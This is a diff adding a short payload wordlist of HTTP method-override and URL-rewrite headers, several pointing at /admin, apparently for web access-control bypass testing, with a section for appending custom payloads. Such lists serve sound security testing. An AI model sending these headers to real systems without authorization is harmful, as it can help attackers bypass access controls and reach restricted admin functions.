@@ -1,0 +1,28 @@
+﻿===========================================================
+CORE PAYLOADS
+===========================================================
+X-HTTP-Method-Override: GET
+X-HTTP-Method-Override: POST
+X-HTTP-Method-Override: HEAD
+X-HTTP-Method-Override: OPTIONS
+X-HTTP-Method-Override: PUT
+X-Method-Override: GET
+X-Method-Override: POST
+X-Method-Override: HEAD
+X-HTTP-Method: GET
+X-HTTP-Method: POST
+X-Original-Method: GET
+X-Original-Method: POST
+X-Override-Method: GET
+X-Override-Method: POST
+X-Rewrite-URL: /
+X-Rewrite-URL: /admin
+X-Original-URL: /
+X-Original-URL: /admin
+
+===========================================================
+CUSTOM APPEND SECTION - HIMANSHU
+===========================================================
+# Add your own payloads below
+# Keep same format
+# One payload per line
